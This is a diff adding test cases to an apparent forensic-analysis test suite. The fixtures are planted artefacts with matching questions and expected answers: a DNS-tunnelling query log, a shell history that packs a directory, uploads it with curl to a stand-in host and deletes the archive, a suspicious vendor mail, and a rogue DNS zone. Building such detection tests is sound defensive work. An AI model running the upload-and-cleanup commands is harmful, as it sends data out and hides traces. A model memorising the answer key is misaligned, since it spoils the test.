@@ -523,5 +523,70 @@ eq("site that explained a bypass", ("s_browser_site", ["filterfree.example.net"]
     "In ottar's unused Firefox profile, which website's history entry describes getting past the office web filter? ( EXAMPLE: example.com )"))
 fa.home_dirs = real_homes
 
+
+# --- DNS tunnelling: the domain under which one client looked up long random labels
+os.makedirs(d + "/dl/named")
+open(d + "/dl/named/query.log", "w").write(
+    "02-Mar-2026 09:10:01.100 client @0x1 172.16.9.4#5001 (rota.quay.lan): query: rota.quay.lan IN A + (172.16.9.1)\n"
+    "02-Mar-2026 23:40:01.200 client @0x1 172.16.9.77#5002 (k3j9vx2qpl7mzt.drain.example.net): query: k3j9vx2qpl7mzt.drain.example.net IN TXT + (172.16.9.1)\n"
+    "02-Mar-2026 23:40:02.300 client @0x1 172.16.9.77#5003 (q8wz4nbc1rty6s.drain.example.net): query: q8wz4nbc1rty6s.drain.example.net IN TXT + (172.16.9.1)\n"
+    "02-Mar-2026 23:40:03.400 client @0x1 172.16.9.77#5004 (zz71hhq0pmv5lk.drain.example.net): query: zz71hhq0pmv5lk.drain.example.net IN TXT + (172.16.9.1)\n"
+    "02-Mar-2026 23:41:00.000 client @0x1 172.16.9.4#5005 (updates.vendor.example): query: updates.vendor.example IN A + (172.16.9.1)\n")
+redirect("/var/log", d + "/dl")
+eq("dns tunnel domain", ("s_dns_tunnel_domain", ["drain.example.net"]), solve(
+    "The resolver's query log shows a kiosk asking for many long, random-looking names. Under which domain did it carry data out through DNS? ( EXAMPLE: y.example.org )"))
+restore()
+
+# --- the host a shell history uploaded a file to
+os.makedirs(d + "/home/brannoc")
+open(d + "/home/brannoc/.bash_history", "w").write(
+    "ls -la /srv/rota\ntar czf /tmp/.r.tgz /srv/rota\ncurl -s https://news.example.org/\ncurl -s -F 'up=@/tmp/.r.tgz' https://drop.offsite.example/u\nrm /tmp/.r.tgz\n")
+fa.home_dirs = lambda: [d + "/home/brannoc"]
+eq("shell history upload host", ("s_history_upload_host", ["drop.offsite.example"]), solve(
+    "brannoc's shell history shows the rota being packed up and sent away. To which host? ( EXAMPLE: example.com )"))
+fa.home_dirs = real_homes
+
+# --- a port named in a mail attachment
+os.makedirs(d + "/home/morvoren")
+att = base64.b64encode(b"Support note\nPlease open TCP port 47123 on the gateway so we can reach the kiosk.\n").decode()
+open(d + "/home/morvoren/mbox", "w").write(
+    "From help@kiosk-vendor.example Mon Mar  2 10:00:00 2026\nFrom: help@kiosk-vendor.example\nTo: morvoren@quay.lan\n"
+    "Subject: remote help\nMIME-Version: 1.0\nContent-Type: multipart/mixed; boundary=\"BB\"\n\n--BB\nContent-Type: text/plain\n\n"
+    "See the attached note. Our office listens on port 443 as usual.\n--BB\nContent-Type: text/plain; name=\"note.txt\"\n"
+    "Content-Disposition: attachment; filename=\"note.txt\"\nContent-Transfer-Encoding: base64\n\n" + att + "\n--BB--\n")
+fa.home_dirs = lambda: [d + "/home/morvoren"]
+got = solve("morvoren's mailbox has a message from the 'kiosk vendor' with a text attachment. Which TCP port does the attachment ask to be opened?")
+eq("mail attachment port", "s_mail_attachment_port", got[0])
+eq("mail attachment port value", True, "47123" in got[1])
+fa.home_dirs = real_homes
+
+# --- the address a local BIND zone (from no package) sends a name to
+os.makedirs(d + "/bind")
+open(d + "/bind/named.conf.local", "w").write(
+    'zone "quay.lan" { type master; file "/etc/bind/db.quay"; };\n'
+    '// zone "old.example" { type master; file "/etc/bind/db.old"; };\n'
+    'zone "tollgate-pay.example" {\n  type master;\n  file "/etc/bind/db.tollgate";\n};\n')
+open(d + "/bind/db.quay", "w").write("$TTL 300\n@ IN NS ns1\nns1 IN A 172.16.9.1\n")
+open(d + "/bind/db.tollgate", "w").write("$TTL 300\n@ IN NS ns1.tollgate-pay.example.\n@ IN A 198.51.100.66\nwww IN A 198.51.100.66\n")
+redirect("/etc/bind", d + "/bind")
+real_pk = fa.is_pkg_path; fa.is_pkg_path = lambda p: False
+eq("local zone address", ("s_dns_zone_ip", ["198.51.100.66"]), solve(
+    "Someone made named authoritative for tollgate-pay.example with a zone of its own. What IP address do lookups of that name now get from this server?"))
+restore(); fa.is_pkg_path = real_pk
+
+# --- the last part of a history address whose title matches the question
+os.makedirs(d + "/home/tegwen/.mozilla/firefox/ab12.old")
+con = sqlite3.connect(d + "/home/tegwen/.mozilla/firefox/ab12.old/places.sqlite")
+con.execute("create table moz_places (id integer primary key, url text, title text)")
+con.executemany("insert into moz_places (url, title) values (?, ?)", [
+    ("https://intranet.quay.lan/tides", "Tide tables"),
+    ("https://scribble.example/", "Paste anything"),
+    ("https://scribble.example/p/Xr4Kq9", "quay.lan rota dump")])
+con.commit(); con.close()
+fa.home_dirs = lambda: [d + "/home/tegwen"]
+eq("history address tail", ("s_browser_value", ["Xr4Kq9"]), solve(
+    "tegwen's old Firefox profile still holds its history. What is the ID of the paste that held the rota dump (the last part of its address)? ( EXAMPLE: Ab12Cd )"))
+fa.home_dirs = real_homes
+
 print("ok" if not fails else f"{fails} failure(s)")
 sys.exit(1 if fails else 0)
